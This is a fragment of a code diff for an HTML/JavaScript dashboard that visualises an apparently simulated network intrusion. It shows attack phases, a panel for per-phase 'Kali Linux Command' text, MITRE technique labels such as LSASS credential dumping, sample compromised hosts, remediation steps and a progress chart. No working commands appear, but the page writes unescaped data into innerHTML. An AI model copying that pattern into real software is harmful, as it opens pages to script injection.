+                    if (item.registry_key) detailsHtml += `<div class="text-xs text-gray-500">${item.registry_key}</div>`;
+                } else if (item.description) {
+                    detailsHtml = `<div class="text-gray-900 font-medium">${item.description}</div>`;
+                } else if (item.phase) {
+                    detailsHtml = `<div class="text-gray-900 font-medium">${item.phase}</div>`;
+                }
+                
+                if (item.command) {
+                    detailsHtml += `<div class="text-xs text-gray-500 font-mono">${item.command.substring(0, 40)}...</div>`;
+                }
+                
+                const source = item.source_ip || item.source || item.process || 'N/A';
+                const target = item.dest_ip || item.dest || 'N/A';
+                
+                const tool = item.tool || item.method || 'Unknown';
+                
+                let statusHtml = '';
+                if (item.status) {
+                    let statusClass = '';
+                    if (item.status === 'SUCCESS') statusClass = 'bg-red-100 text-red-700';
+                    else if (item.status === 'DETECTED') statusClass = 'bg-yellow-100 text-yellow-700';
+                    else if (item.status === 'BLOCKED') statusClass = 'bg-green-100 text-green-700';
+                    else statusClass = 'bg-gray-100 text-gray-700';
+                    
+                    statusHtml = `<span class="px-2 py-1 rounded-full text-xs font-medium ${statusClass}">${item.status}</span>`;
+                } else if (item.severity) {
+                    let severityClass = '';
+                    if (item.severity === 'critical') severityClass = 'text-red-700 bg-red-100 border-red-300';
+                    else if (item.severity === 'high') severityClass = 'text-red-600 bg-red-50 border-red-200';
+                    else if (item.severity === 'medium') severityClass = 'text-yellow-600 bg-yellow-50 border-yellow-200';
+                    else if (item.severity === 'low') severityClass = 'text-green-600 bg-green-50 border-green-200';
+                    else severityClass = 'text-gray-600 bg-gray-50 border-gray-200';
+                    
+                    statusHtml = `<span class="px-2 py-1 rounded-full text-xs font-medium border ${severityClass}">${item.severity}</span>`;
+                }
+                
+                row.innerHTML = `
+                    <td class="py-3 text-gray-900 font-mono text-xs">${item.timestamp}</td>
+                    <td class="py-3">${detailsHtml}</td>
+                    <td class="py-3 text-gray-600 font-mono text-xs">
+                        ${source && `<div>From: ${source}</div>`}
+                        ${target && target !== 'N/A' ? `<div>To: ${target}</div>` : ''}
+                    </td>
+                    <td class="py-3">
+                        <span class="text-xs bg-gray-100 text-gray-700 px-2 py-1 rounded">${tool}</span>
+                    </td>
+                    <td class="py-3">${statusHtml}</td>
+                `;
+                
+                resultsTableBody.appendChild(row);
+            });
+            
+            resultsContainer.classList.remove('hidden');
+            
+            // Scroll to results
+            resultsContainer.scrollIntoView({ behavior: 'smooth' });
+        }
+
+        function getSeverityColor(severity) {
+            switch(severity) {
+                case 'critical': return 'text-red-700 bg-red-100 border-red-300';
+                case 'high': return 'text-red-600 bg-red-50 border-red-200';
+                case 'medium': return 'text-yellow-600 bg-yellow-50 border-yellow-200';
+                case 'low': return 'text-green-600 bg-green-50 border-green-200';
+                default: return 'text-gray-600 bg-gray-50 border-gray-200';
+            }
+        }
+
+        function getPhaseColor(phase) {
+            const colors = {
+                'Reconnaissance': 'bg-blue-500',
+                'Enumeration': 'bg-indigo-500', 
+                'Vulnerability Scanning': 'bg-purple-500',
+                'Initial Access': 'bg-red-500',
+                'Code Execution': 'bg-red-600',
+                'Privilege Escalation': 'bg-red-700',
+                'Persistence': 'bg-orange-500',
+                'Credential Dumping': 'bg-red-800',
+                'Lateral Movement': 'bg-yellow-600',
+                'Data Exfiltration': 'bg-red-900'
+            };
+            return colors[phase] || 'bg-gray-500';
+        }
+
+        function renderAttackTimeline() {
+            attackTimelineEl.innerHTML = '';
+            
+            attackTimeline.forEach((phase, index) => {
+                const phaseEl = document.createElement('div');
+                phaseEl.className = `flex items-start space-x-4 p-4 rounded-lg border cursor-pointer transition-all ${
+                    selectedPhase === index ? 'border-red-500 bg-red-50' : 'border-gray-200 hover:border-red-300 hover:bg-red-25'
+                }`;
+                phaseEl.innerHTML = `
+                    <div class="w-3 h-3 rounded-full mt-2 flex-shrink-0 ${getPhaseColor(phase.phase)}"></div>
+                    <div class="flex-grow">
+                        <div class="flex items-center justify-between mb-2">
+                            <h4 class="font-medium text-gray-900">${phase.phase}</h4>
+                            <span class="px-2 py-1 rounded-full text-xs font-medium border ${getSeverityColor(phase.severity)}">
+                                ${phase.severity.toUpperCase()}
+                            </span>
+                        </div>
+                        <p class="text-sm text-gray-600 mb-2">${phase.description}</p>
+                        <div class="flex items-center space-x-4 text-xs text-gray-500">
+                            <span>🕐 ${phase.time}</span>
+                            <span>🔧 ${phase.tool}</span>
+                            <span>🎯 ${phase.mitre}</span>
+                        </div>
+                    </div>
+                `;
+                
+                phaseEl.addEventListener('click', () => {
+                    selectedPhase = selectedPhase === index ? null : index;
+                    renderAttackTimeline();
+                });
+                
+                if (selectedPhase === index) {
+                    const detailsEl = document.createElement('div');
+                    detailsEl.className = 'mt-4 p-3 bg-gray-900 text-green-400 rounded font-mono text-xs';
+                    detailsEl.innerHTML = `
+                        <div class="text-gray-400 mb-1">Kali Linux Command:</div>
+                        <div>${phase.command}</div>
+                        <div class="text-gray-400 mt-2 mb-1">Detected By:</div>
+                        <div class="text-yellow-400">${phase.detectedBy.join(', ')}</div>
+                    `;
+                    phaseEl.querySelector('.flex-grow').appendChild(detailsEl);
+                }
+                
+                attackTimelineEl.appendChild(phaseEl);
+            });
+        }
+
+        function renderCompromisedSystems() {
+            const systems = [
+                { ip: '192.168.1.100', hostname: 'WIN-WEB-01', status: 'Compromised', role: 'Web Server', impact: 'High' },
+                { ip: '192.168.1.101', hostname: 'WIN-DB-01', status: 'At Risk', role: 'Database Server', impact: 'Critical' },
+                { ip: '192.168.1.102', hostname: 'WIN-DC-01', status: 'Monitoring', role: 'Domain Controller', impact: 'Critical' }
+            ];
+            
+            compromisedSystemsEl.innerHTML = '';
+            
+            systems.forEach(system => {
+                const systemEl = document.createElement('div');
+                systemEl.className = 'flex items-center justify-between p-3 border rounded';
+                systemEl.innerHTML = `
+                    <div>
+                        <p class="font-medium text-gray-900">${system.hostname}</p>
+                        <p class="text-sm text-gray-600">${system.ip} - ${system.role}</p>
+                    </div>
+                    <div class="text-right">
+                        <span class="px-2 py-1 rounded-full text-xs font-medium ${
+                            system.status === 'Compromised' ? 'bg-red-100 text-red-700' :
+                            system.status === 'At Risk' ? 'bg-yellow-100 text-yellow-700' :
+                            'bg-blue-100 text-blue-700'
+                        }">
+                            ${system.status}
+                        </span>
+                        <p class="text-xs text-gray-500 mt-1">Impact: ${system.impact}</p>
+                    </div>
+                `;
+                
+                compromisedSystemsEl.appendChild(systemEl);
+            });
+        }
+
+        function renderMitreTechniques() {
+            const techniques = [
+                { id: 'T1046', name: 'Network Service Scanning', phase: 'Discovery' },
+                { id: 'T1210', name: 'Exploitation of Remote Services', phase: 'Initial Access' },
+                { id: 'T1059', name: 'Command and Scripting Interpreter', phase: 'Execution' },
+                { id: 'T1068', name: 'Exploitation for Privilege Escalation', phase: 'Privilege Escalation' },
+                { id: 'T1547.001', name: 'Registry Run Keys', phase: 'Persistence' },
+                { id: 'T1003.001', name: 'LSASS Memory', phase: 'Credential Access' },
+                { id: 'T1570', name: 'Lateral Tool Transfer', phase: 'Lateral Movement' },
+                { id: 'T1041', name: 'Exfiltration Over C2 Channel', phase: 'Exfiltration' }
+            ];
+            
+            mitreTechniquesEl.innerHTML = '';
+            
+            techniques.forEach(technique => {
+                const techniqueEl = document.createElement('div');
+                techniqueEl.className = 'flex items-center justify-between p-2 bg-gray-50 rounded';
+                techniqueEl.innerHTML = `
+                    <div>
+                        <span class="font-mono text-xs text-gray-700">${technique.id}</span>
+                        <p class="text-sm text-gray-900">${technique.name}</p>
+                    </div>
+                    <span class="text-xs text-gray-600 bg-white px-2 py-1 rounded">
+                        ${technique.phase}
+                    </span>
+                `;
+                
+                mitreTechniquesEl.appendChild(techniqueEl);
+            });
+        }
+
+        function renderRecommendedActions() {
+            const actions = [
+                { number: 1, color: 'bg-red-500', title: 'Isolate Compromised Systems', description: 'Immediately quarantine 192.168.1.100' },
+                { number: 2, color: 'bg-red-500', title: 'Block Attacker IP', description: 'Add 192.168.1.200 to firewall blocklist' },
+                { number: 3, color: 'bg-yellow-500', title: 'Reset Compromised Credentials', description: 'Force password reset for affected accounts' },
+                { number: 4, color: 'bg-yellow-500', title: 'Apply Security Patches', description: 'Update MS17-010 on all Windows systems' },
+                { number: 5, color: 'bg-blue-500', title: 'Forensic Analysis', description: 'Collect memory dumps and disk images' }
+            ];
+            
+            recommendedActionsEl.innerHTML = '';
+            
+            actions.forEach(action => {
+                const actionEl = document.createElement('div');
+                actionEl.className = 'flex items-start space-x-2';
+                actionEl.innerHTML = `
+                    <div class="w-5 h-5 ${action.color} text-white rounded-full flex items-center justify-center text-xs font-bold">${action.number}</div>
+                    <div>
+                        <p class="font-medium text-gray-900">${action.title}</p>
+                        <p class="text-gray-600">${action.description}</p>
+                    </div>
+                `;
+                
+                recommendedActionsEl.appendChild(actionEl);
+            });
+        }
+
+        function renderAttackProgressionChart() {
+            const chartContainer = document.getElementById('attack-progression-chart');
+            const width = chartContainer.clientWidth;
+            const height = 300;
+            
+            // Create SVG element
+            const svg = document.createElementNS("http://www.w3.org/2000/svg", "svg");
+            svg.setAttribute("width", "100%");
+            svg.setAttribute("height", "100%");
+            svg.setAttribute("viewBox", `0 0 ${width} ${height}`);
+            
+            // Draw chart background
+            const chartBg = document.createElementNS("http://www.w3.org/2000/svg", "rect");
+            chartBg.setAttribute("width", width);
+            chartBg.setAttribute("height", height);
+            chartBg.setAttribute("fill", "#f9fafb");
+            svg.appendChild(chartBg);
+            
+            // Draw grid lines
+            for (let i = 0; i <= 5; i++) {
+                const y = height - 40 - (i * 40);
+                const line = document.createElementNS("http://www.w3.org/2000/svg", "line");
+                line.setAttribute("x1", 60);
+                line.setAttribute("y1", y);
+                line.setAttribute("x2", width - 20);
+                line.setAttribute("y2", y);
+                line.setAttribute("stroke", "#e5e7eb");
+                svg.appendChild(line);
+                
+                const text = document.createElementNS("http://www.w3.org/2000/svg", "text");
+                text.setAttribute("x", 50);
+                text.setAttribute("y", y + 4);
+                text.setAttribute("text-anchor", "end");
+                text.setAttribute("font-size", "10");
+                text.setAttribute("fill", "#6b7280");
+                text.textContent = i;
+                svg.appendChild(text);
+            }
+            
+            // Draw data points and lines
+            const colors = {
+                reconnaissance: "#3b82f6",
+                exploitation: "#ef4444",
+                persistence: "#f97316",
+                exfiltration: "#7c2d12"
+            };
+            
+            const metrics = ['reconnaissance', 'exploitation', 'persistence', 'exfiltration'];
+            
+            metrics.forEach(metric => {
+                const points = [];
+                
+                attackProgressData.forEach((item, index) => {
+                    const x = 80 + (index * (width - 100) / (attackProgressData.length - 1));
+                    const y = height - 40 - (item[metric] * 40);
+                    points.push({x, y});
+                    
+                    const circle = document.createElementNS("http://www.w3.org/2000/svg", "circle");
+                    circle.setAttribute("cx", x);
+                    circle.setAttribute("cy", y);
+                    circle.setAttribute("r", 4);
+                    circle.setAttribute("fill", colors[metric]);
+                    svg.appendChild(circle);
+                });
+                
+                // Draw line
+                for (let i = 1; i < points.length; i++) {
+                    const line = document.createElementNS("http://www.w3.org/2000/svg", "line");
+                    line.setAttribute("x1", points[i-1].x);
+                    line.setAttribute("y1", points[i-1].y);
+                    line.setAttribute("x2", points[i].x);
+                    line.setAttribute("y2", points[i].y);
+                    line.setAttribute("stroke", colors[metric]);
+                    line.setAttribute("stroke-width", "2");
+                    svg.appendChild(line);
+                }
+            });
+            
+            // Draw X-axis labels
+            attackProgressData.forEach((item, index) => {
+                const x = 80 + (index * (width - 100) / (attackProgressData.length - 1));
+                
+                const text = document.createElementNS("http://www.w3.org/2000/svg", "text");
+                text.setAttribute("x", x);
+                text.setAttribute("y", height - 15);
+                text.setAttribute("text-anchor", "middle");
+                text.setAttribute("font-size", "10");
+                text.setAttribute("fill", "#6b7280");
+                text.textContent = item.time;
+                svg.appendChild(text);
+            });
+            
+            // Draw legend
+            const legendItems = [
+                { color: "#3b82f6", label: "Reconnaissance" },
+                { color: "#ef4444", label: "Exploitation" },
+                { color: "#f97316", label: "Persistence" },
+                { color: "#7c2d12", label: "Exfiltration" }
+            ];
+            
+            legendItems.forEach((item, index) => {
+                const y = 20 + (index * 20);
+                
+                const rect = document.createElementNS("http://www.w3.org/2000/svg", "rect");
+                rect.setAttribute("x", width - 120);
+                rect.setAttribute("y", y);
+                rect.setAttribute("width", 10);
+                rect.setAttribute("height", 10);
+                rect.setAttribute("fill", item.color);
+                svg.appendChild(rect);
+                
+                const text = document.createElementNS("http://www.w3.org/2000/svg", "text");
+                text.setAttribute("x", width - 105);
+                text.setAttribute("y", y + 8);
+                text.setAttribute("font-size", "10");
+                text.setAttribute("fill", "#374151");
+                text.textContent = item.label;
+                svg.appendChild(text);
+            });
+            
+            chartContainer.appendChild(svg);
+        }
+
+        // Make chart responsive
+        window.addEventListener('resize', function() {
+            const chartContainer = document.getElementById('attack-progression-chart');
+            chartContainer.innerHTML = '';
+            renderAttackProgressionChart();
+        });
+    </script>
+</body>
+</html>
